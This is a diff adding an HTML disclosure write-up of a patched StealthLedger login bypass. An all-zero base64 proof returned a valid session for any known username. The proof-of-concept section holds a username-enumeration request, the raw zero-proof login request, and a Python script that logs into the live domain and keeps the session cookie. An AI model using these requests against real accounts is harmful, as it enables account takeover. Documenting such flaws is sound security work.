@@ -1,0 +1,176 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<style>
+  body { font-family: system-ui, -apple-system, "Segoe UI", Arial, sans-serif; max-width: 800px; margin: 2rem auto; padding: 0 1rem; line-height: 1.55; color: #111; }
+  h1 { font-size: 1.55rem; margin: 0 0 .25rem; }
+  h2 { font-size: 1.15rem; margin-top: 2rem; padding-bottom: .2rem; border-bottom: 1px solid #ddd; }
+  h3 { font-size: 1rem; margin: 1.25rem 0 .35rem; }
+  p { margin: .5rem 0; }
+  .meta { color: #555; font-size: .9rem; margin-bottom: 1rem; }
+  .tag { display: inline-block; font-size: .7rem; font-weight: 700; letter-spacing: .03em; text-transform: uppercase; padding: .05rem .35rem; border: 1px solid #999; border-radius: 3px; margin-right: .35rem; vertical-align: 1px; }
+  .confirmed { background: #e8f5e9; border-color: #7cb342; }
+  .reported { background: #e3f2fd; border-color: #64b5f6; }
+  .tested { background: #e3f2fd; border-color: #64b5f6; }
+  .inferred { background: #fff8e1; border-color: #ffb300; }
+  table { border-collapse: collapse; width: 100%; margin: .75rem 0; font-size: .9rem; }
+  th, td { border: 1px solid #ccc; text-align: left; padding: .35rem .5rem; vertical-align: top; }
+  th { background: #f5f5f5; }
+  pre { background: #f5f5f5; border: 1px solid #ddd; padding: .75rem; overflow-x: auto; font-size: .82rem; line-height: 1.45; }
+  code { font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; }
+  pre.hl { background: #f6f8fa; }
+  .hl .c { color: #6e7781; font-style: italic; }
+  .hl .k { color: #cf222e; }
+  .hl .s { color: #0a3069; }
+  .hl .n { color: #0550ae; }
+  .hl .f { color: #8250df; }
+  .hl .t { color: #953800; }
+  ul, ol { padding-left: 1.3rem; margin: .4rem 0; }
+  li { margin: .3rem 0; }
+  .note { color: #555; font-size: .87rem; }
+  a { color: #0645ad; }
+  footer { margin-top: 2.5rem; padding-top: .75rem; border-top: 1px solid #ddd; color: #666; font-size: .82rem; }
+</style>
+</head>
+<body>
+
+<h1>StealthLedger's blank-proof login bypass (SL-2026-001)</h1>
+
+<p><strong>TL;DR:</strong> StealthLedger published a critical, now-patched login flaw. <code>POST /api/auth/login</code> accepted an all-zero 32-byte <code>proof</code> for accounts with only one saved login proof, because a missing second verifier fell back to a zero-filled buffer instead of refusing the login. That issued a valid session for any account whose username or 12-digit account number was known. The vault encryption was <strong>not</strong> broken: vaults are AES-256-GCM encrypted on the device, and StealthLedger never has the passphrase, passkey or recovery phrase. I reproduced the zero-proof login, the session cookie, and single-factor account changes on my own account.</p>
+
+<h2>Discovery and testing</h2>
+<i>[12/26/26 3:34 PM] Verified it with a test account: sign-up status tells you whether a username exists, and sending an all-zero proof to <code>/api/auth/login</code> returns a valid session for that account. Couldn't break the encryption, so full account takeover was the next best thing.</i>
+<p>StealthLedger's report says it was reported on December 26, 2026, patched on December 27, 2026, and had been present since September 2, 2026. Only my own account was tested on.</p>
+
+<table>
+  <tr><th>Field</th><th>Detail</th></tr>
+  <tr><td>Report ID</td><td>SL-2026-001</td></tr>
+  <tr><td>Severity</td><td>Critical, 9.4 out of 10 (CVSS 3.1)</td></tr>
+  <tr><td>CVSS vector</td><td><code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:H/A:H</code></td></tr>
+  <tr><td>Present since</td><td>September 2, 2026</td></tr>
+  <tr><td>Reported</td><td>December 26, 2026</td></tr>
+  <tr><td>Patched</td><td>December 27, 2026</td></tr>
+  <tr><td>Affected</td><td>Website and iPhone app accounts; the fault was server-side</td></tr>
+  </table>
+
+<h2>Timeline</h2>
+<table>
+  <tr><th>Date (2026)</th><th>Event</th></tr>
+  <tr><td>Sep 2</td><td><span class="tag reported">Reported</span> Fault present since this date, per StealthLedger.</td></tr>
+  <tr><td>Dec 26</td><td><span class="tag confirmed">Confirmed</span> Reported to StealthLedger.</td></tr>
+  <tr><td>Dec 26</td><td><span class="tag tested">Tested</span> I reproduced zero-proof login on my own account and confirmed full authenticated access with the returned session cookie.</td></tr>
+  <tr><td>Dec 27</td><td><span class="tag confirmed">Confirmed</span> Patched: missing or blank proofs are always refused. All users signed out, older site copies with the fault removed, automatic tests added, and security changes now require confirmation.</td></tr>
+</table>
+
+<h2>How it worked</h2>
+<p>StealthLedger's published explanation is short and precise: logging in sends a proof derived from the user's passphrase or passkey, and the server compares it with the proof saved for the account. An account can have two saved proofs. When the second one was missing, the server compared against a placeholder made of zeros instead of refusing. An all-zero proof therefore matched any account that had only one login method.</p>
+
+<h3>1. Find a valid username <span class="tag tested">Tested</span></h3>
+<p>The sign-up endpoint reports whether a username is taken. StealthLedger lists "sign-up saying a username is taken" as something they already know about and do not reward on its own, but it is enough to obtain a valid username for this login bug. Account numbers are 12 random digits and much harder to guess. The name of a passkey did not work as a username, though passkey accounts were still affected when their username or account number was known.</p>
+
+<h3>2. Send an all-zero proof <span class="tag confirmed">Confirmed</span> <span class="tag tested">Tested</span></h3>
+<p>With 32 zero bytes encoded as base64 for the <code>proof</code>, the server returned success instead of an error, created a session for the target account, and returned a <code>csrf</code> token. The published report says the missing second verifier fell back to a zero-filled buffer. The login and vault-unlock steps are separate, which is why this bypassed authentication without exposing the encrypted vault.</p>
+
+<h3>3. Use the session for full account control <span class="tag tested">Tested</span></h3>
+<p>The returned <code>Set-Cookie</code> gives a valid authenticated session, and the <code>csrf</code> value is returned in the JSON body. Our test requests carried no prior cookies and still received full account access. Once authenticated, the account endpoints need only that single factor: there was no re-confirmation for changing the email, passphrase, key, or other account actions.</p>
+
+<h2>What someone could and could not do</h2>
+<h3>Could <span class="tag confirmed">Confirmed</span></h3>
+<ul>
+  <li>See the account number, username and email, if an email was added.</li>
+  <li>Download the encrypted vault, replace it, or delete the account.</li>
+  <li>Change the email or login details, and change account settings through the single-factor authenticated session.</li>
+</ul>
+<h3>Could not <span class="tag confirmed">Confirmed</span></h3>
+<ul>
+  <li>Read holdings or decrypt the vault. Logging in and unlocking the vault are separate steps; the bug got past only the first.</li>
+  <li>Open a downloaded vault copy without the vault passphrase, passkey or recovery phrase. Vaults are encrypted on the device with AES-256-GCM before reaching StealthLedger, which never has those secrets.</li>
+  <li>Bypass the remaining risk of someone guessing a weak or reused vault passphrase which is why StealthLedger asks affected users to change short or reused passphrases.</li>
+</ul>
+
+<h2>Proof of Concept</h2>
+<p class="note">Only my own account was tested on. These requests are from my test account; user IDs and tokens are redacted.</p>
+
+<h3>1. Check whether a username exists</h3>
+<pre class="hl"><code><span class="k">POST</span> /api/auth/signup
+<span class="t">Content-Type</span>: application/json
+
+{
+  <span class="s">"username"</span>: <span class="s">"target_username"</span>,
+  <span class="s">"email"</span>: <span class="s">"testing@example.com"</span>,
+  <span class="s">"salt"</span>: <span class="s">"&lt;salt&gt;"</span>,
+  <span class="s">"verifier"</span>: <span class="s">"&lt;verifier&gt;"</span>,
+  <span class="s">"invite"</span>: <span class="k">null</span>,
+  <span class="s">"pow"</span>: { <span class="s">"challenge"</span>: <span class="s">"..."</span>, <span class="s">"nonce"</span>: <span class="s">"..."</span> }
+}
+
+<span class="c"># Response if the username is taken:</span>
+{ <span class="s">"error"</span>: <span class="s">"username_taken"</span> }</code></pre>
+
+<h3>2. Log in with an all-zero proof</h3>
+<pre class="hl"><code><span class="k">POST</span> /api/auth/login
+<span class="t">Content-Type</span>: application/json
+
+{
+  <span class="s">"username"</span>: <span class="s">"sl_53039_cbafd8"</span>,
+  <span class="s">"proof"</span>: <span class="s">"AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA="</span>
+}
+
+<span class="c"># Response: HTTP 200, sets a session cookie, returns user id and CSRF token</span>
+{
+  <span class="s">"ok"</span>: <span class="k">true</span>,
+  <span class="s">"userId"</span>: <span class="s">"umkbc_..."</span>,
+  <span class="s">"csrf"</span>: <span class="s">"B0PR..."</span>
+}</code></pre>
+<p class="note"><code>AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA=</code> is base64 for 32 zero bytes. The response also included <code>Set-Cookie</code>, giving a valid session without any cookies being sent first.</p>
+
+<h3>3. Authenticated account changes</h3>
+<pre class="hl"><code><span class="c"># No prior cookies were sent. The session cookie from step 2 is enough.</span>
+<span class="c"># Account endpoints accepted changes to email, passphrase, key and vault actions</span>
+<span class="c"># with only that single point of authentication and no confirmation step.</span></code></pre>
+
+<h3>Python PoC (login and session check)</h3>
+<pre class="hl"><code><span class="k">import</span> base64
+<span class="k">import</span> requests
+
+BASE = <span class="s">"https://stealthledger.io"</span>
+USERNAME = <span class="s">"sl_53039_cbafd8"</span>  <span class="c"># replace with a username that exists</span>
+
+<span class="c"># 32 zero bytes, base64 encoded</span>
+proof = base64.b64encode(<span class="s">b"\x00"</span> * <span class="n">32</span>).decode()
+<span class="c"># -&gt; "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA="</span>
+
+s = requests.Session()
+r = s.post(
+    <span class="s">f"{BASE}/api/auth/login"</span>,
+    json={<span class="s">"username"</span>: USERNAME, <span class="s">"proof"</span>: proof},
+)
+print(r.status_code, r.json())
+
+<span class="c"># r.json() contains {"ok": true, "userId": "...", "csrf": "..."}</span>
+<span class="c"># s.cookies holds the valid session cookie. Account setting endpoints</span>
+<span class="c"># (email, passphrase, vault) then accept changes with that session alone.</span></code></pre>
+
+<h2>What StealthLedger did</h2>
+<ul>
+  <li><span class="tag confirmed">Confirmed</span> A missing or blank proof is now always refused.</li>
+  <li><span class="tag confirmed">Confirmed</span> Signed everyone out, so any login obtained this way stopped working.</li>
+  <li><span class="tag confirmed">Confirmed</span> Removed older copies of the site that still had the fault.</li>
+  <li><span class="tag confirmed">Confirmed</span> Added automatic tests for this attack that run before each release.</li>
+  <li><span class="tag confirmed">Confirmed</span> Security changes now ask the user to confirm it's them, so a copied login can't take over an account.</li>
+</ul>
+
+<h2>Were accounts affected?</h2>
+<p>StealthLedger says: <strong>if you created your account before December 27, 2026, treat it as affected.</strong> Accounts created after the patch are not. Affected means someone could have got past the login; it does not mean the vault was opened. Their records show no sign this was used against anyone's account other than in testing, but the records do not cover every login, so they cannot rule it out. Affected users are advised to log in again, check email and holdings, review login methods, and change short or reused vault passphrases.</p>
+
+<h2>Sources</h2>
+<ul>
+  <li><a href="https://stealthledger.io/bug-bounty#reports">StealthLedger bug bounty page published report SL-2026-001</a></li>
+  <li><a href="https://stealthledger.io/security">StealthLedger security page</a></li>
+  <li><a href="https://stealthledger.io/docs/threat-model.md">StealthLedger threat model</a> and <a href="https://stealthledger.io/docs/cryptography.md">cryptography documentation</a></li>
+</ul>
+
+</body>
+</html>
